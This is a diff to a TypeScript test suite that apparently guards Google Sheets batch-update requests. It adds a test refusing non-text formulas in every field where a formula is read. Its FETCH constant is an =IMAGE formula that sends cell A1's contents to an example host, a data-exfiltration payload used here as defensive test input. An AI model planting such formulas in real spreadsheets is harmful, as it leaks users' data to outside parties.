@@ -25,6 +25,7 @@ import { ID } from "./harness.ts";
 
 const FETCH = '=IMAGE("https://example.com/?x="&A1)';
 type Request = (typeof batchUpdateSpreadsheet.input.Type)["requests"][number];
+type Json = Request[string];
 /** A batch as a caller without the contract's types sends it, refused ones too. */
 const batch = async (requests: readonly Request[]) =>
   await asked(untyped(batchUpdateSpreadsheet), {
@@ -92,27 +93,27 @@ const cell = (held: Request) => ({
 });
 /** Each place in a request where Google reads a formula. */
 const WHERE = [
-  (formula: string) => ({
+  (formula: Json) => ({
     updateCells: cell({ userEnteredValue: { formulaValue: formula } }),
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     appendCells: {
       rows: [{ values: [{ userEnteredValue: { formulaValue: formula } }] }],
       sheetId: 0,
     },
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     repeatCell: { cell: { userEnteredValue: { formulaValue: formula } } },
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     updateCells: cell({ pivotTable: { values: [{ formula }] } }),
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     setDataValidation: {
       rule: { condition: { values: [{ userEnteredValue: formula }] } },
     },
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     addConditionalFormatRule: {
       rule: {
         booleanRule: {
@@ -121,12 +122,12 @@ const WHERE = [
       },
     },
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     updateConditionalFormatRule: {
       rule: { gradientRule: { minpoint: { value: formula } } },
     },
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     addFilterView: {
       filter: {
         criteria: {
@@ -135,7 +136,7 @@ const WHERE = [
       },
     },
   }),
-  (formula: string) => ({
+  (formula: Json) => ({
     addTable: {
       table: {
         columnProperties: [
@@ -180,6 +181,24 @@ test("a formula in a request is held to what a typed one is, wherever Google rea
     { repeatCell: { cell: { userEnteredValue: { stringValue: FETCH } } } },
   ]);
   assert.equal(text.changes.length, 1);
+});
+
+test("a formula or an address that is no text is refused, since nobody could read it", async () => {
+  for (const held of [[FETCH], { a: FETCH }, 1, null]) {
+    for (const [at, request] of [
+      ...WHERE.map((where) => where(held)),
+      {
+        updateCells: cell({
+          userEnteredFormat: { textFormat: { link: { uri: held } } },
+        }),
+      },
+    ].entries()) {
+      // oxlint-disable-next-line no-await-in-loop -- one after the other, so each is seen alone
+      const { failure, sent } = await batch([request]);
+      assert.match(String(failure), /is written as text/u, `${at}`);
+      assert.equal(sent.length, 0);
+    }
+  }
 });
 
 test("a field nobody looked at is refused by name, at any depth", async () => {
